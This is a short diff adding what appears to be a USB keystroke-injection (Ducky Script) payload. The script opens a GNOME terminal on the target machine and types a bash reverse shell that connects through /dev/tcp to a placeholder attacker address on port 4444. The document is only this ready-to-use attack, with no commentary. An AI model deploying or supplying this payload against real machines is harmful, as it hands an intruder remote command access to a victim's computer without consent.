@@ -1,0 +1,9 @@
+DELAY 1000
+GUI t
+DELAY 300
+STRING gnome-terminal
+DELAY 500
+ENTER
+DELAY 1000
+STRING bash -c 'bash -i >& /dev/tcp/YOUR-ATTACKER-IP/4444 0>&1'
+ENTER
